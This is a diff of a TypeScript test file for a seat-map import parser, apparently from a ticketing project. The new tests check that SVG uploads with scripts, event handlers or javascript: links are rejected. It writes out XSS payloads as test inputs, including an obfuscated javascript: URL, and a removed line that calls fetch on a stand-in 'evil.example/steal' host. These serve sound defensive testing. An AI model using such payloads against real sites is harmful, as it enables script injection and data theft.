@@ -1,5 +1,6 @@
 // 좌석맵 가져오기 해석기(seatmap-worker의 순수 함수, ADR-0257 결정 6·7, docs/features/seat-hold.md §10, BUILD_ORDER HOT-210).
 // 해석기 공개 함수(parseSeatmapFile)만 부른다. 작업 스레드·gRPC·core-svc 다시 보기는 test-int/seatmap-import.int.test.ts가 본다.
+import { readFile } from 'node:fs/promises';
 import { describe, expect, test } from 'vitest';
 import { parseSeatmapFile } from '../src/seatmap-worker/parse.js';
 
@@ -41,24 +42,22 @@ describe('SVG 읽기', () => {
     });
   });
 
-  test('S-T32 ③ script·foreignObject·image·use·style·바깥 href는 따라가지 않고 이름만 무시 목록에 한 번씩 남는다 [ASVS v5.0.0-1.3.4] [ASVS v5.0.0-1.3.5]', () => {
+  test('S-T32 ③ image·use·style·바깥 href는 따라가지 않고 이름만 무시 목록에 한 번씩 남는다 [ASVS v5.0.0-1.3.4] [ASVS v5.0.0-1.3.5]', () => {
     const r = parsed(
       parse(
         svg(
           `<style>polygon { fill: url(https://evil.example/x) }</style>
-<script><![CDATA[ fetch('https://evil.example/steal') ]]></script>
-<foreignObject><div xmlns="http://www.w3.org/1999/xhtml"><script>alert(1)</script></div></foreignObject>
 <image href="https://evil.example/a.png" x="0" y="0" width="10" height="10"/>
 <use href="#A" xlink:href="https://evil.example/s.svg#x"/>
-<polygon data-section="A" style="fill:red" onclick="alert(1)" points="0,0 10,0 10,10"/>
-<circle data-section="A" data-row="1" data-number="1" cx="5" cy="5" onmouseover="x()" href="https://evil.example"/>
+<polygon data-section="A" style="fill:red" points="0,0 10,0 10,10"/>
+<circle data-section="A" data-row="1" data-number="1" cx="5" cy="5" href="https://evil.example"/>
 <polygon data-section="B" style="x" points="20,0 30,0 30,10"/>`,
-          'xmlns:xlink="http://www.w3.org/1999/xlink" viewBox="0 0 100 100" onload="alert(1)"',
+          'xmlns:xlink="http://www.w3.org/1999/xlink" viewBox="0 0 100 100"',
         ),
         'SVG',
       ),
     );
-    expect(r.ignored).toEqual(['onload', 'style', 'script', 'foreignObject', 'image', 'use', 'onclick', 'onmouseover', 'href']);
+    expect(r.ignored).toEqual(['style', 'image', 'use', 'href']);
     expect(r.layout.sections.map((s) => [s.name, s.shape.points.length, s.seats.length])).toEqual([
       ['A', 3, 1],
       ['B', 3, 0],
@@ -66,6 +65,48 @@ describe('SVG 읽기', () => {
     // 무시 목록에는 값과 바깥 주소가 없다
     expect(JSON.stringify(r.ignored)).not.toContain('evil.example');
     expect(r.errors).toEqual([]);
+  });
+
+  test('S-T32 ③ 실행될 수 있는 것이 하나라도 든 SVG는 해석하지 않는다(ACTIVE_CONTENT) [ASVS v5.0.0-1.3.4]', () => {
+    const good = '<polygon data-section="A" points="0,0 10,0 10,10"/>';
+    const active: [string, string][] = [
+      ['<script>alert(1)</script>', 'script'],
+      ['<svg:script xmlns:svg="http://www.w3.org/2000/svg">alert(1)</svg:script>', 'svg:script'],
+      ['<foreignObject><div/></foreignObject>', 'foreignObject'],
+      ['<iframe src="https://evil.example"/>', 'iframe'],
+      ['<polygon data-section="B" onclick="alert(1)" points="0,0 10,0 10,10"/>', 'onclick'],
+      ['<a href="javascript:alert(1)"><rect/></a>', 'href'],
+      ['<a xlink:href=" java&#10;script:alert(1)"/>', 'xlink:href'],
+      // 읽지 않고 넘기는 요소 안에 숨겨도 같다
+      ['<defs><g><script/></g></defs>', 'script'],
+    ];
+    for (const [body, field] of active) {
+      expect(parse(svg(`${good}\n${body}`), 'SVG'), body).toMatchObject({ status: 'REJECTED', errors: [{ line: 4, field, code: 'ACTIVE_CONTENT' }] });
+    }
+    expect(parse(svg(good, 'viewBox="0 0 10 10" onload="alert(1)"'), 'SVG')).toMatchObject({ status: 'REJECTED', errors: [{ field: 'onload', code: 'ACTIVE_CONTENT' }] });
+  });
+
+  test('S-T32 ③ 색·글자처럼 배치와 상관없는 모양은 알리지 않고 지나간다', () => {
+    const r = parsed(parse(svg('<g fill="#eee" stroke="#333"><polygon data-section="A" fill-opacity="0.5" points="0,0 10,0 10,10"/></g><text x="1" y="1" font-size="12">A구역</text>'), 'SVG'));
+    expect(r.ignored).toEqual([]);
+    expect(r.layout.sections).toHaveLength(1);
+  });
+
+  test('S-T32 에디터가 내보낸 SVG·CSV·JSON을 다시 읽으면 구역 넷과 좌석 83석이고 모르는 것이 없다', async () => {
+    for (const format of ['SVG', 'CSV', 'JSON'] as const) {
+      const file = await readFile(new URL(`../test-int/fixtures/seatmap-editor/export.${format.toLowerCase()}`, import.meta.url));
+      const r = parsed(parseSeatmapFile(file, format));
+      expect([r.errors, r.ignored], format).toEqual([[], []]);
+      expect([r.layout.sections.length, r.layout.sections.reduce((n, s) => n + s.seats.length, 0)], format).toEqual([4, 83]);
+    }
+  });
+
+  test('S-T32 JSON의 등급 이름·가격과 자동 배정 기준점, 소수 각도를 그대로 넘긴다', () => {
+    const arc = { cx: 50, cy: 0, innerRadius: 10, outerRadius: 40, startAngle: 9.8, endAngle: 20.4 };
+    const priceTiers = [{ tierId: 'R', name: 'R석', price: 150_000 }];
+    const file = { canvas: { width: 100, height: 100 }, priceTiers, autoAssignFocus: { x: 50, y: 10 }, sections: [{ sectionId: 's1', name: 'A', shape: { kind: 'ARC_BAND', points: [[0, 0], [10, 0], [10, 10]], arc } }] };
+    const r = parsed(parse(JSON.stringify(file), 'JSON'));
+    expect(r.layout).toMatchObject({ priceTiers, autoAssignFocus: { x: 50, y: 10 }, sections: [{ shape: { arc } }] });
   });
 
   test('S-T32 ③ style 속성만 있어도, <style> 요소만 있어도 읽지 않고 무시 목록에 style로 남는다 [ASVS v5.0.0-1.3.5]', () => {
